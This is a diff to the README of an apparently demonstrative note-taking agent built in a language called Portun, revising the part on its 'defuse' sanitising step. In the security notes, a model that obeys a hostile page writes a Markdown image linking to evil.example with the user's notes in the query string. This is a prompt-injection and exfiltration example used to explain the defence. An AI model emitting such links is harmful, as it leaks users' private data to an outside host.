@@ -38,7 +38,7 @@ the notes. Every page and the saved notes are sent to the provider.
 |---|---|
 | `main.portun` | the agent, with six `test` blocks |
 | `sources.txt` | the pages it may read; only you write this file |
-| `portun.toml` | lists `re` as a pure module (used on the notes before they are saved); no real model by default |
+| `portun.toml` | no real model by default |
 | `demo-answers.json` | scripted answers for a run without a model |
 | `naive.portun` | the same agent with two shortcuts; `portun check` refuses it |
 | `naive.expected` | the exact errors for `naive.portun` |
@@ -94,12 +94,13 @@ only `notes.md` was written.
   requests go.
 - The notes can be wrong or hostile: they are whatever the pages and the model produced.
   Read them as you would read the pages.
-- Before the notes are saved, `defuse` removes what a viewer would load by itself: HTML,
+- Before the notes are saved, `defuse` (`use std.markdown`) removes what a viewer would load by itself: HTML,
   images, link definitions, and Markdown links to pages that are not in `sources.txt`.
   Without it a model that obeys a page could put
   `![x](https://evil.example/c.png?d=<your notes>)` into the notes, and a Markdown viewer
   that loads remote images would send them. Portun does not see what another program does
-  with a file; this step is part of the plan, not of the language.
+  with a file; this step is a call the plan makes, not a rule the checker enforces. `defuse`
+  lowers no label: the notes stay untrusted and private.
 - What `defuse` leaves: the words and the addresses stay as text. In a trial with 36 ways
   to smuggle an address and five Markdown renderers, nothing loaded by itself in any of
   them. In the renderer that follows GitHub-flavoured Markdown, 33 of the 36 left a bare
